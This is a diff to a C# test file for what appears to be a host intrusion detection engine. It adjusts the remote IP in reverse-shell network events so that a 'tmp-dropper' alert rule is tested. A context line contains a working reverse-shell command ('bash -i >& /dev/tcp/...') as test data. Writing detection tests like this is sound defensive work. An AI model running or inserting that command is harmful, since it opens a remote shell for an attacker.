@@ -109,7 +109,7 @@ internal static class PartM
         // does not fire on the process event alone.
         ctx.Check("malware M5: reverse shell from /tmp fires tmp-dropper (when net event follows)", revshellAlerts.All(a => a.RuleName != "tmp-dropper"));
 
-        var revshellNet = new NetEvent(2006, "10.0.0.5:4444", "10.0.0.5", 4444, "SYN-SENT", m0.AddSeconds(1));
+        var revshellNet = new NetEvent(2006, "10.0.0.5:4444", "203.0.113.9", 4444, "SYN-SENT", m0.AddSeconds(1));
         var revshellNetAlerts = engine.Process(revshellNet, m0.AddSeconds(1));
         ctx.Check("malware M5: reverse shell + net fires tmp-dropper", revshellNetAlerts.Any(a => a.RuleName == "tmp-dropper"));
 
@@ -230,7 +230,7 @@ internal static class PartM
 
         var procEvent4 = new ProcessEvent(2019, 1, "init", "revshell", "/tmp/revshell", "/tmp", 1000, "bash -i >& /dev/tcp/10.0.0.5/4444 0>&1", m0);
         engine.Process(procEvent4, m0);
-        var netEvent3 = new NetEvent(2019, "10.0.0.5:4444", "10.0.0.5", 4444, "SYN-SENT", m0.AddSeconds(1));
+        var netEvent3 = new NetEvent(2019, "10.0.0.5:4444", "203.0.113.9", 4444, "SYN-SENT", m0.AddSeconds(1));
         var netAlerts3 = engine.Process(netEvent3, m0.AddSeconds(1));
         ctx.Check("malware M18: reverse shell + C2 net fires tmp-dropper", netAlerts3.Any(a => a.RuleName == "tmp-dropper"));
 
